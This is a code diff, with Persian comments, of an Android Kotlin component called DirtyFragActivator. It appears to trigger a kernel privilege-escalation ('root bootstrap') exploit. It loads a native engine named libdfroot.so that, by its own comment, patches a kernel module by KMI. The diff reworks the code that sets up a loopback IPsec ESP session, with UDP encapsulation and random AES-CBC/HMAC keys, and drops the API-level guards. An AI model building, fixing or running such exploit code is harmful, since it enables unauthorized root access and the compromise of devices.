@@ -4,8 +4,6 @@ import android.content.Context
 import android.net.IpSecAlgorithm
 import android.net.IpSecManager
 import android.net.IpSecTransform
-import android.os.Build
-import androidx.annotation.RequiresApi
 import java.io.File
 import java.net.DatagramSocket
 import java.net.InetAddress
@@ -19,7 +17,6 @@ object DirtyFragActivator {
      * موتور خودش ماژول کرنل را بر اساس KMI انتخاب/پچ می‌کند و bootstrap روت را کامل می‌کند.
      * پنجره اجرا حدود ۷۰ ثانیه است — در این مدت دوباره اجرا نکن.
      */
-    @RequiresApi(Build.VERSION_CODES.S)
     fun activate(ctx: Context, onLog: (String) -> Unit): Boolean {
         val engine = File(ctx.applicationInfo.nativeLibraryDir, "libdfroot.so")
         if (!engine.exists() || engine.length() == 0L) {
@@ -69,16 +66,15 @@ object DirtyFragActivator {
     )
 
     /**
-     * ساخت UdpEncapsulationSocket + SPI + transform واقعی AES-CBC/HMAC-SHA256.
-     * همه فراخوانی‌ها با امضای رسمی SDK:
-     *  - openUdpEncapsulationSocket()
-     *  - allocateSecurityParameterIndex(address)
-     *  - IpSecTransform.Builder(ctx).setEncryption(..).setAuthentication(..)
-     *      .buildUdpEncapsulationTransform()
-     *  - transform.applyUdpEncapsulation(socket, port)   <-- دو آرگومان
+     * ساخت ESP واقعی با APIهای تأییدشده مستندات رسمی Android:
+     *  - IpSecManager.openUdpEncapsulationSocket()
+     *  - IpSecManager.allocateSecurityParameterIndex(InetAddress)
+     *  - SecurityParameterIndex.getSpi()
+     *  - IpSecTransform.Builder:
+     *      .setEncryption(..).setAuthentication(..).setIpv4Encapsulation(socket, remotePort)
+     *      .buildTransportModeTransform(destinationAddress, spi)
      *  - applyTransportModeTransform(socket, direction, transform)
      */
-    @RequiresApi(Build.VERSION_CODES.S)
     private fun openEsp(ctx: Context, onLog: (String) -> Unit): EspSession? {
         var transform: IpSecTransform? = null
         var senderSocket: DatagramSocket? = null
@@ -87,16 +83,19 @@ object DirtyFragActivator {
         return try {
             val ipsec = ctx.getSystemService(Context.IPSEC_SERVICE) as IpSecManager
 
+            // سوکت encapsulation از خود IpSecManager (نه سوکت دستی)
             val encap = ipsec.openUdpEncapsulationSocket()
             encapSocket = encap
             val encapPort = encap.port
 
-            val sender = DatagramSocket(0, InetAddress.getByName("127.0.0.1"))
+            // SPI و سوکت فرستنده به 127.0.0.1
+            val dest = InetAddress.getByName("127.0.0.1")
+            val sender = DatagramSocket(0, dest)
             senderSocket = sender
 
-            val spi = ipsec.allocateSecurityParameterIndex(InetAddress.getByName("0.0.0.0"))
+            val spi = ipsec.allocateSecurityParameterIndex(dest)
             spiIndex = spi
-            val spiId = spi.spiId
+            val spiId = spi.spi
 
             val rnd = SecureRandom()
             val encKey = ByteArray(32)
@@ -104,16 +103,15 @@ object DirtyFragActivator {
             val authKey = ByteArray(32)
             rnd.nextBytes(authKey)
 
-            val builder = IpSecTransform.Builder(ctx)
-            builder.setEncryption(IpSecAlgorithm(IpSecAlgorithm.CRYPT_AES_CBC, encKey))
-            builder.setAuthentication(
-                IpSecAlgorithm(IpSecAlgorithm.AUTH_HMAC_SHA256, authKey, authKey.size * 4)
-            )
-            val t = builder.buildUdpEncapsulationTransform()
+            val t = IpSecTransform.Builder(ctx)
+                .setEncryption(IpSecAlgorithm(IpSecAlgorithm.CRYPT_AES_CBC, encKey))
+                .setAuthentication(
+                    IpSecAlgorithm(IpSecAlgorithm.AUTH_HMAC_SHA256, authKey, authKey.size * 4)
+                )
+                // UDP encapsulation روی سوکت encap، پورت مقصد همان پورت encap
+                .setIpv4Encapsulation(encap, encapPort)
+                .buildTransportModeTransform(dest, spi)
             transform = t
-
-            // امضای درست: (socket, port) — دو آرگومان
-            t.applyUdpEncapsulation(encap, encapPort)
 
             ipsec.applyTransportModeTransform(sender, IpSecTransform.DIRECTION_IN, t)
             ipsec.applyTransportModeTransform(sender, IpSecTransform.DIRECTION_OUT, t)
@@ -123,11 +121,12 @@ object DirtyFragActivator {
                 keyHex.append(String.format("%02x", b))
             }
 
-            onLog("ESP آماده شد: encap=$encapPort sender=${sender.localPort} spi=$spiId")
+            val senderPort = sender.localPort
+            onLog("ESP آماده شد: encap=$encapPort sender=$senderPort spi=$spiId")
 
             EspSession(
                 encapPort,
-                sender.localPort,
+                senderPort,
                 spiId,
                 keyHex.toString(),
             ) {
